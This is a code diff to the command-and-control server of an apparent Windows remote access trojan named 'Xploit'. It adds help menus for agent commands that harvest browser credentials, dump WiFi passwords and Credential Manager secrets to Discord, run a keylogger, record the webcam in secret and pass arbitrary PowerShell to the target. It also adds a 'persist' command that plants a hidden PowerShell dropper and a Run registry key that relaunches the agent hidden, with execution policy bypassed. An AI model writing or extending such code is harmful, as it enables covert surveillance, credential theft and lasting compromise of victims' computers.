@@ -415,9 +415,10 @@ async def get_task(request: Request):
     # Only update CWD from the header if the session has NO task currently
     # queued or running — prevents a stale background agent from silently
     # overwriting CWD mid-command and causing directory jumps.
-    cwd = request.headers.get("X-Agent-CWD", "").strip()
-    if cwd and not s.current_task:
-        s.cwd = cwd
+    # NOTE: CWD is intentionally NOT updated from the polling header here.
+    # Updating from get_task causes drift when a background poll arrives
+    # mid-command and overwrites what submit_result just confirmed.
+    # CWD is only updated on submit_result (the authoritative source).
     if s.current_task:
         t              = s.current_task
         s.current_task = ""
@@ -593,10 +594,11 @@ def main():
 {M}    ║  {W}list-sessions                connect <session_id>     {M}║
 {C}    ║  {W}session-exit                 session-stop <id>        {C}║
 {P}    ╠══════════════════ {W}AGENT COMMANDS{P} ══════════════════════╣
-{M}    ║  {W}screenshot  pic  harvest-browsers   download          {M}║
-{C}    ║  {W}dump / dump-all  dump-os  dump-wifi  dump-credman     {C}║
-{M}    ║  {W}key-capture      exit-capture       kill-agent        {M}║
-{C}    ║  {W}livecam-start    livecam-stop       livecam-save      {C}║
+{M}    ║  {W}screenshot  pic    harvest-browsers     download      {M}║
+{C}    ║  {W}dump / dump-all    dump-os  dump-wifi   dump-credman  {C}║
+{M}    ║  {W}key-capture        exit-capture         kill-agent    {M}║
+{C}    ║  {W}livecam-start      livecam-stop         livecam-save  {C}║
+{P}    ║  {W}persist             unpersist            help          {P}║
 {P}    ╚════════════════════════════════════════════════════════{P}╝
     """)
 
@@ -682,7 +684,22 @@ def main():
                         print(f"[+] Session {sid} stopped.")
                     continue
 
-                print(f"[-] Unknown command. Type list-sessions or connect <id>.")
+                # help (registry mode)
+                if c == "help":
+                    C2 = "\033[38;5;51m"
+                    M2 = "\033[38;5;171m"
+                    P2 = "\033[38;5;135m"
+                    W2 = "\033[1;37m"
+                    X2 = "\033[0m"
+                    print(f"\n{P2}  ╔══════════════════ {W2}REGISTRY COMMANDS{P2} ═════════════════════╗")
+                    print(f"{P2}  ║  {C2}list-sessions{X2}              — list all connected agents   {P2}║")
+                    print(f"{P2}  ║  {C2}connect <session_id>{X2}       — interact with a session     {P2}║")
+                    print(f"{P2}  ║  {C2}session-stop <session_id>{X2}  — kill agent on target        {P2}║")
+                    print(f"{P2}  ║  {C2}exit{X2}                       — shut down Xploit            {P2}║")
+                    print(f"{P2}  ╚═══════════════════════════════════════════════════════════╝{X2}\n")
+                    continue
+
+                print(f"[-] Unknown command. Type 'help' to see available commands.")
                 continue
 
             # ── Session mode prompt ────────────────────────────────────────
@@ -711,6 +728,43 @@ def main():
             if c == "session-exit":
                 print(f"[*] Detached from {ACTIVE_SESSION_ID}. Session remains active.")
                 ACTIVE_SESSION_ID = None
+                continue
+
+            # help (session mode)
+            if c == "help":
+                C2 = "\033[38;5;51m"
+                M2 = "\033[38;5;171m"
+                P2 = "\033[38;5;135m"
+                G2 = "\033[38;5;82m"
+                W2 = "\033[1;37m"
+                X2 = "\033[0m"
+                print(f"\n{P2}  ╔══════════════════ {W2}SESSION COMMANDS{P2} ══════════════════════╗")
+                print(f"{P2}  ║  {C2}session-exit{X2}        — detach (session remains alive)    {P2}║")
+                print(f"{P2}  ║  {C2}list-sessions{X2}       — show all sessions                 {P2}║")
+                print(f"{P2}  ║  {C2}kill-agent{X2}          — terminate agent on target          {P2}║")
+                print(f"{P2}  ╠══════════════════ {W2}RECON & EXFIL{P2} ═════════════════════════╣")
+                print(f"{P2}  ║  {C2}screenshot{X2}          — silent screen capture → ./images  {P2}║")
+                print(f"{P2}  ║  {C2}pic{X2}                 — webcam snapshot (Discord or local) {P2}║")
+                print(f"{P2}  ║  {C2}harvest-browsers{X2}    — browsers/wifi/creds ZIP → ./exfil  {P2}║")
+                print(f"{P2}  ║  {C2}download <path>{X2}     — pull a file from target            {P2}║")
+                print(f"{P2}  ╠══════════════════ {W2}DISCORD DUMP{P2} ══════════════════════════╣")
+                print(f"{P2}  ║  {C2}dump-all{X2}            — full harvest ZIP → Discord         {P2}║")
+                print(f"{P2}  ║  {C2}dump-os{X2}             — OS/hardware info → Discord         {P2}║")
+                print(f"{P2}  ║  {C2}dump-wifi{X2}           — WiFi passwords → Discord           {P2}║")
+                print(f"{P2}  ║  {C2}dump-credman{X2}        — Credential Manager → Discord       {P2}║")
+                print(f"{P2}  ╠══════════════════ {W2}KEYLOGGER{P2} ═════════════════════════════╣")
+                print(f"{P2}  ║  {C2}key-capture{X2}         — start background keylogger         {P2}║")
+                print(f"{P2}  ║  {C2}exit-capture{X2}        — stop keylogger + upload log        {P2}║")
+                print(f"{P2}  ╠══════════════════ {W2}WEBCAM{P2} ════════════════════════════════╣")
+                print(f"{P2}  ║  {C2}livecam-start{X2}       — start hidden webcam recording      {P2}║")
+                print(f"{P2}  ║  {C2}livecam-stop{X2}        — stop + send to Discord             {P2}║")
+                print(f"{P2}  ║  {C2}livecam-save{X2}        — stop + save to ./recordings/       {P2}║")
+                print(f"{P2}  ╠══════════════════ {W2}PERSISTENCE{P2} ══════════════════════════╣")
+                print(f"{P2}  ║  {C2}persist{X2}             — install HKCU Run registry key      {P2}║")
+                print(f"{P2}  ║  {C2}unpersist{X2}           — remove persistence + cleanup       {P2}║")
+                print(f"{P2}  ╠══════════════════ {W2}PASSTHROUGH{P2} ══════════════════════════╣")
+                print(f"{P2}  ║  {W2}Any other input{X2}     — sent directly as a PowerShell cmd  {P2}║")
+                print(f"{P2}  ╚═══════════════════════════════════════════════════════════╝{X2}\n")
                 continue
 
             # list-sessions (available in both modes)
@@ -1071,6 +1125,43 @@ def main():
                         "}else{Write-Output '[-] No camera — check driver is installed.'}"
                     )
                 print(_send_encoded(ps, timeout=30.0))
+                continue
+
+            # persist — install HKCU Run key + hidden dropper script
+            if c == "persist":
+                url = CALLBACK_URL
+                payload_enc = generate_ps_payload(url)
+                # Escape single-quotes for PS here-string safety
+                payload_esc = payload_enc.replace("'", "''")
+                print("[*] Installing persistence (HKCU Run key)...")
+                ps = (
+                    "$ap=\"$env:APPDATA\\Microsoft\\WindowsXploit.ps1\";"
+                    f"'{payload_esc}'|Set-Content $ap -Encoding ASCII;"
+                    "attrib +h $ap;"
+                    # Use PS double-double-quote ("") to embed a literal " inside a double-quoted string.
+                    # $ap is expanded at build time by PS, baking the full path into the registry value.
+                    # Registry value ends up as:
+                    #   powershell.exe -NoP -NonI -W Hidden -ExecutionPolicy Bypass
+                    #       -Command "IEX (Get-Content 'C:\...\WindowsXploit.ps1' -Raw)"
+                    "$rv=\"powershell.exe -NoP -NonI -W Hidden -ExecutionPolicy Bypass -Command \"\"IEX (Get-Content '$ap' -Raw)\"\"\";"
+                    "Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' "
+                    "-Name 'WindowsXploit' -Value $rv;"
+                    "Write-Output '[+] Persistence installed. Agent will auto-start on login.'"
+                )
+                print(_send(ps, timeout=20.0))
+                continue
+
+            # unpersist — remove HKCU Run key + dropper file
+            if c == "unpersist":
+                print("[*] Removing persistence...")
+                ps = (
+                    "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' "
+                    "-Name 'WindowsXploit' -EA 0;"
+                    "$ap=\"$env:APPDATA\\Microsoft\\WindowsXploit.ps1\";"
+                    "if(Test-Path $ap){attrib -h $ap;Remove-Item $ap -Force -EA 0};"
+                    "Write-Output '[+] Persistence removed.'"
+                )
+                print(_send(ps, timeout=20.0))
                 continue
 
             # download <path>
